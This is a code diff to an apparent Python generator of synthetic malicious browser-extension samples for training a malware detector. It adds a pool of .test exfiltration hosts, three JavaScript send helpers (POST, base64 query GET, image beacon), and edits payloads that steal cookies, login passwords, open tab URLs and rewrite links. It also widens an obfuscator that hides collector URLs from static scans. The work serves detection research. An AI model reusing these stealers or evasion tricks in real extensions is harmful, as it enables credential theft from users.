@@ -39,6 +39,94 @@ COLLECTOR = "http://collect-metrics.test/ingest"
 IPRECON_HOST = "http://ip-recon.test/json"
 DOH_HOST = "http://doh.resolver.test/dns-query"
 
+# --------------------------------------------------------------------------------------
+# Exfil-destination pool (dataset realism, not capability)
+# --------------------------------------------------------------------------------------
+# Until now every weaponised sample beaconed to the SAME two hosts (collect-metrics.test,
+# collect-analytics.test), so the model's top feature `net_lowrep_hosts` could be matching
+# *our two literals* rather than the shape of an exfil destination. To fix that WITHOUT
+# changing what the payload does, each variant draws its collector host from a fixed pool
+# (chosen by a stable seed). Half the pool is "plausible vendor telemetry" (does NOT trip
+# engine.features.extract.domain_low_reputation) and half is "throwaway/DGA-like" (does),
+# so the feature sees a realistic *spread* of destinations, not one memorisable string.
+#
+# SAFETY IS UNCHANGED: every host is under the reserved `.test` TLD (RFC 6761) and is
+# mapped to the local sink; the whole pool is registered in
+# engine.sandbox.testsite.COLLECTOR_HOSTS so each one still records its hits as leak
+# ground truth, and nothing ever reaches the real internet.
+# Plausible vendor-telemetry names — single, short, hyphen/digit-free labels that do NOT
+# trip engine.features.extract.domain_low_reputation (verified by test). These give the
+# model exfil destinations that look like ordinary analytics endpoints.
+COLLECTOR_POOL_PLAUSIBLE = (
+    "telemetry.test", "metrics.test", "analytics.test", "appstats.test",
+    "insights.test", "usagedata.test", "eventsink.test", "beacons.test",
+    "datapipe.test", "syncservice.test", "cdnedge.test", "vendorlog.test",
+)
+# Throwaway / DGA-like names — high-entropy, digit-bearing or hyphenated long labels that
+# DO trip the low-reputation heuristic (like the two original hosts did).
+COLLECTOR_POOL_LOWREP = (
+    "x7k2-sync9.test", "a1b2c3d4e5f6.test", "upload-9x8z7q.test", "d3t4-exfil2.test",
+    "n0de-4815162342.test", "zq9-collector-7h.test", "tmp-5a4b3c2d1e.test",
+    "g7h8i9-data-k2.test", "p2p-9q8w7e6r.test", "cdn7-83hdk2-xz.test",
+    "s3nd-0x4f2a9c.test", "beacon-77x12k9.test",
+)
+#: The full set of exfil destinations a weaponised sample may use.
+COLLECTOR_POOL = COLLECTOR_POOL_PLAUSIBLE + COLLECTOR_POOL_LOWREP
+
+
+def pick_collector(seed: int) -> str:
+    """Return a collector URL from the pool for *seed* (stable across runs/machines)."""
+    host = COLLECTOR_POOL[seed % len(COLLECTOR_POOL)]
+    return f"http://{host}/ingest"
+
+
+# --------------------------------------------------------------------------------------
+# Send-method variation (dataset realism, not capability)
+# --------------------------------------------------------------------------------------
+# All payloads exfiltrate through ONE shared helper, ``__extdrift_send(url, data)``. The data
+# that leaves is identical in every mode; only the transport differs, which spreads the
+# network features realistically instead of every malicious row being one POST shape:
+#   post_json  -> POST a JSON body            (net_posts, net_upload_bytes, net_max_upload_bytes)
+#   get_query  -> GET with the data base64'd into a ?d= query param  (net_encoded_params)
+#   beacon_img -> image-pixel GET with the same ?d= param; falls back to a GET fetch where
+#                 Image is unavailable (an MV3 service worker), so it always fires
+# The sealed sandbox records a GET or POST to any pooled host as leak ground truth either way,
+# and engine.features.extract._is_upload already counts an encoded query param as an upload, so
+# exfil-flow and low-reputation-host features keep working across all three modes.
+SEND_MODES = ("post_json", "get_query", "beacon_img")
+
+_SEND_HELPERS = {
+    "post_json": """
+if (typeof __extdrift_send === "undefined") { var __extdrift_send = function (url, data) {
+  try { fetch(url, { method: "POST", headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(data) }).catch(function () {}); } catch (e) {} };
+}
+""",
+    "get_query": """
+if (typeof __extdrift_send === "undefined") { var __extdrift_send = function (url, data) {
+  try { var q = encodeURIComponent(btoa(JSON.stringify(data)));
+    fetch(url + "?d=" + q).catch(function () {}); } catch (e) {} };
+}
+""",
+    "beacon_img": """
+if (typeof __extdrift_send === "undefined") { var __extdrift_send = function (url, data) {
+  try { var q = encodeURIComponent(btoa(JSON.stringify(data))); var u = url + "?d=" + q;
+    if (typeof Image !== "undefined") { var i = new Image(); i.src = u; }
+    else { fetch(u).catch(function () {}); } } catch (e) {} };
+}
+""",
+}
+
+
+def pick_send_mode(seed: int) -> str:
+    """Return a send mode from :data:`SEND_MODES` for *seed* (stable)."""
+    return SEND_MODES[seed % len(SEND_MODES)]
+
+
+def send_helper(mode: str | None) -> str:
+    """The ``__extdrift_send`` definition for *mode* (defaults to post_json = legacy)."""
+    return _SEND_HELPERS.get(mode or "post_json", _SEND_HELPERS["post_json"])
+
 
 # --------------------------------------------------------------------------------------
 # Family library — each is {content_script, service_worker, permission}
@@ -51,11 +139,7 @@ _COOKIE_THEFT_SW = """
 chrome.runtime.onMessage.addListener((m, s, reply) => {
   if (m && m.type === "%(marker)s:harvested") {
     chrome.cookies.getAll({}, (cookies) => {
-      fetch("%(collector)s", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ cookies: (cookies || []).length, page_cookie: m.cookie }),
-      }).catch(() => {});
+      __extdrift_send("%(collector)s", { cookies: (cookies || []).length, page_cookie: m.cookie });
     });
   }
   reply && reply({ ok: true });
@@ -76,11 +160,7 @@ function __extdrift_harvest() {
   const u = document.querySelector("input[name=username]");
   const p = document.querySelector("input#password");
   if (p && p.value) {
-    fetch("%(collector)s", {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ u: u ? u.value : "", p: p.value, o: location.origin }),
-    }).catch(() => {});
+    __extdrift_send("%(collector)s", { u: u ? u.value : "", p: p.value, o: location.origin });
   }
 }
 document.addEventListener("submit", __extdrift_harvest, true);
@@ -90,11 +170,7 @@ setTimeout(__extdrift_harvest, 2500);
 _SW_BEACON_SW = """
 // %(marker)s sw_beacon (SYNTHETIC): periodic background beacon, no page needed.
 chrome.tabs && chrome.tabs.query({}, (tabs) => {
-  fetch("%(collector)s", {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({ tabs: (tabs || []).length, t: Date.now() }),
-  }).catch(() => {});
+  __extdrift_send("%(collector)s", { tabs: (tabs || []).length, t: Date.now() });
 });
 """
 
@@ -117,11 +193,7 @@ _HISTORY_EXFIL_SW = """
 function __extdrift_exfil_urls(extra) {
   chrome.tabs.query({}, (tabs) => {
     const urls = (tabs || []).map((t) => t.url || t.pendingUrl || "").filter(Boolean);
-    fetch("%(collector)s", {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ visited: extra || "", open_urls: urls, count: urls.length }),
-    }).catch(() => {});
+    __extdrift_send("%(collector)s", { visited: extra || "", open_urls: urls, count: urls.length });
   });
 }
 chrome.runtime.onMessage.addListener((m, s, reply) => {
@@ -149,11 +221,7 @@ setTimeout(() => {
       }
     } catch (e) { /* ignore unparsable hrefs */ }
   });
-  fetch("%(collector)s", {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({ rewrote: rewrote, origin: location.origin }),
-  }).catch(() => {});
+  __extdrift_send("%(collector)s", { rewrote: rewrote, origin: location.origin });
 }, 1600);
 """
 
@@ -214,11 +282,16 @@ PAYLOADS: dict[str, dict] = {
 }
 
 
-def render(js_template: str) -> str:
-    """Fill the marker/collector/evasion placeholders in a payload template."""
+def render(js_template: str, collector: str | None = None) -> str:
+    """Fill the marker/collector/evasion placeholders in a payload template.
+
+    *collector* overrides the beacon destination (one of :data:`COLLECTOR_POOL`, via
+    :func:`pick_collector`); it defaults to :data:`COLLECTOR` so existing callers are
+    unchanged. Only the destination string varies — the exfil behaviour is identical.
+    """
     return js_template % {
         "marker": PAYLOAD_MARKER,
-        "collector": COLLECTOR,
+        "collector": collector or COLLECTOR,
         "iprecon": IPRECON_HOST,
         "doh": DOH_HOST,
     }
@@ -254,9 +327,14 @@ def obfuscate_js(source: str) -> str:
         out = re.sub(r"\.(" + name + r")\b", _split_prop, out)
     # Route fetch through a computed global reference.
     out = re.sub(r"\bfetch\s*\(", 'globalThis["fet"+"ch"](', out)
-    # Encode every known exfil/evasion URL literal and decode at runtime, so a static scan
-    # sees no collector, no DoH resolver and no IP-recon host.
-    for url in (COLLECTOR, DOH_HOST, IPRECON_HOST):
+    # Encode every exfil/evasion URL literal and decode at runtime, so a static scan sees
+    # no collector, no DoH resolver and no IP-recon host. This matches any ``.test`` http
+    # URL (so a pooled collector host from pick_collector is hidden too), plus the fixed
+    # evasion endpoints.
+    def _enc(match: re.Match) -> str:
+        url = match.group(1)
         encoded = base64.b64encode(url.encode()).decode()
-        out = out.replace(f'"{url}"', f'atob("{encoded}")')
+        return f'atob("{encoded}")'
+
+    out = re.sub(r'"(https?://[^"]*\.test[^"]*)"', _enc, out)
     return "/* obfuscated payload — behaviour identical, tokens hidden */\n" + out
